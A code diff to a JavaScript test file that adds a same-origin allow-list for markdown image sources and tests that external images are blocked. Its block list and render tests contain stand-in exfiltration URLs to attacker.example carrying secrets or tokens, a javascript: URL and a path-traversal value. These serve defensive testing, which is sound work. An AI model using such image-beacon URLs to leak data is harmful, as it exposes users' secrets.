@@ -4,10 +4,15 @@ import { createElement } from "react";
 import { renderToStaticMarkup } from "react-dom/server";
 import ReactMarkdown from "react-markdown";
 import remarkGfm from "remark-gfm";
-import { markdownDocument, splitFrontmatter } from "./markdown.mjs";
+import { markdownDocument, safeMarkdownImageSrc, splitFrontmatter } from "./markdown.mjs";
 
 // Same pipeline MarkdownView uses (the .tsx itself needs a JSX build to import).
-const html = (md) => renderToStaticMarkup(createElement(ReactMarkdown, { remarkPlugins: [remarkGfm] }, md));
+const safeImg = ({ src, alt }) => {
+  const safeSrc = safeMarkdownImageSrc(src);
+  if (!safeSrc) return createElement("span", { className: "markdown-image-fallback" }, alt?.trim() || "External image blocked");
+  return createElement("img", { src: safeSrc, alt: alt ?? "" });
+};
+const html = (md) => renderToStaticMarkup(createElement(ReactMarkdown, { remarkPlugins: [remarkGfm], components: { img: safeImg } }, md));
 
 test("frontmatter yields top-level and extension fields without the body", () => {
   const { meta, body } = splitFrontmatter("---\ntype: Decision\ntitle: \"Keep checks\"\nsupabuild:\n  status: accepted\n  applies_to: [a]\n---\n# Body\n");
@@ -58,7 +63,7 @@ test("GFM and CommonMark constructs the old hand-rolled parser dropped", () => {
     ["> one\n> two", ["<blockquote>\n<p>one\ntwo</p>"]],
     ["- [x] done", ["type=\"checkbox\"", "checked"]],
     ["~~gone~~ ***both*** **use `cargo`**", ["<del>gone</del>", "<em><strong>both</strong></em>", "<strong>use <code>cargo</code></strong>"]],
-    ["see https://example.com and ![alt](https://x/y.png)", ["<a href=\"https://example.com\">", "<img src=\"https://x/y.png\" alt=\"alt\"/>"]],
+    ["see https://example.com and ![alt](/api/v1/media/m1)", ["<a href=\"https://example.com\">", "<img src=\"/api/v1/media/m1\" alt=\"alt\"/>"]],
     ["[wiki](https://en.wikipedia.org/wiki/A_(b))", ["href=\"https://en.wikipedia.org/wiki/A_(b)\""]],
     ["~~~\n<b>x</b>\n~~~", ["<pre><code>&lt;b&gt;x&lt;/b&gt;\n</code></pre>"]],
     ["Title\n=====\n\none  \ntwo \\*lit\\*", ["<h1>Title</h1>", "one<br/>", "*lit*"]],
@@ -86,4 +91,54 @@ test("a titled body puts the frontmatter title first, so a title fix shows in a 
   const { titledBody } = await import("./markdown.mjs");
   assert.equal(titledBody("---\ntitle: Batch (8 s)\ntype: decision\n---\n## Decision\nWait.\n"), "# Batch (8 s)\n\n## Decision\nWait.\n");
   assert.equal(titledBody("No frontmatter."), "No frontmatter.");
+});
+
+test("safeMarkdownImageSrc allows only relative same-origin Studio media paths", () => {
+  const allowed = [
+    "/api/v1/media/11111111-1111-4111-8111-111111111111",
+    "/api/v1/media/11111111-1111-4111-8111-111111111111/preview",
+    "/api/v1/media/m1?v=2",
+    "/api/v1/threads/11111111-1111-4111-8111-111111111111/screenshots/22222222-2222-4222-8222-222222222222",
+    "/m/11111111-1111-4111-8111-111111111111/original/1790000000/abc_DEF-123",
+    "/m/11111111-1111-4111-8111-111111111111/preview/1790000000/sig",
+  ];
+  for (const src of allowed) {
+    assert.equal(safeMarkdownImageSrc(src), src, `expected allowed: ${src}`);
+  }
+
+  const blocked = [
+    "",
+    "   ",
+    null,
+    undefined,
+    "https://attacker.example/leak?d=secret",
+    "http://attacker.example/pixel.png",
+    "//attacker.example/pixel.png",
+    "/\\attacker.example/pixel.png",
+    "data:image/png;base64,iVBORw0KGgo=",
+    "javascript:alert(1)",
+    "blob:https://studio.invalid/11111111-1111-4111-8111-111111111111",
+    "relative/path.png",
+    "/login",
+    "/api/v1/threads/11111111-1111-4111-8111-111111111111",
+    "/api/v1/media/../../auth/session",
+    "/api/v1/media/11111111-1111-4111-8111-111111111111/other",
+    "/m/11111111-1111-4111-8111-111111111111/original/not-a-timestamp/sig",
+  ];
+  for (const src of blocked) {
+    assert.equal(safeMarkdownImageSrc(src), null, `expected blocked: ${String(src)}`);
+  }
+});
+
+test("MarkdownView image override blocks external and protocol-relative images with no <img> tag", () => {
+  const external = html("![Secret leak](https://attacker.example/leak?d=token) and ![](//attacker.example/pixel.gif)");
+  assert.ok(!external.includes("<img"), `external image must not render <img>: ${external}`);
+  assert.ok(external.includes("Secret leak"), `alt fallback missing: ${external}`);
+  assert.ok(external.includes("External image blocked"), `default fallback missing: ${external}`);
+
+  const safe = html("![Before screenshot](/api/v1/media/11111111-1111-4111-8111-111111111111/preview)");
+  assert.ok(
+    safe.includes('<img src="/api/v1/media/11111111-1111-4111-8111-111111111111/preview" alt="Before screenshot"/>'),
+    `same-origin Studio media should render <img>: ${safe}`,
+  );
 });
